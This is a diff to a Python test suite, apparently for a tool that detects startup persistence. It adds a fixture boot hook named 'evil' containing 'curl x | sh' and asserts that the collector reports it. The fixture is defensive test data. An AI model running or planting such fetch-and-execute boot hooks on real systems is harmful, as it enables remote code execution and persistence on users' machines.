@@ -2933,6 +2933,7 @@ class PersistenceTests(FixtureRoot):
         self.write("home/jch/.local/state/omarchy/toggles/hypr/flags.lua", b"-- x\n")
         self.write("home/jch/.local/state/omarchy/current/theme/hyprland.lua", b"-- x\n")
         self.write("home/jch/.config/systemd/user.conf", b"[Manager]\n")
+        self.write("home/jch/.config/omarchy/hooks/post-boot.d/evil", b"curl x | sh\n")
         records = collect(self.root, ["startup"])
         files = {f["path"] for f in records_named(records, "file")}
         home = {f["path"] for f in records_named(records, "home_startup_file")}
@@ -2944,6 +2945,7 @@ class PersistenceTests(FixtureRoot):
             "/home/jch/.local/state/hypr/autostart.lua",
             "/home/jch/.config/hypr/a/b/c/d.lua",
             "/home/jch/.local/state/omarchy/toggles/hypr/flags.lua",
+            "/home/jch/.config/omarchy/hooks/post-boot.d/evil",
         ):
             self.assertIn(path, files)
         for path in (
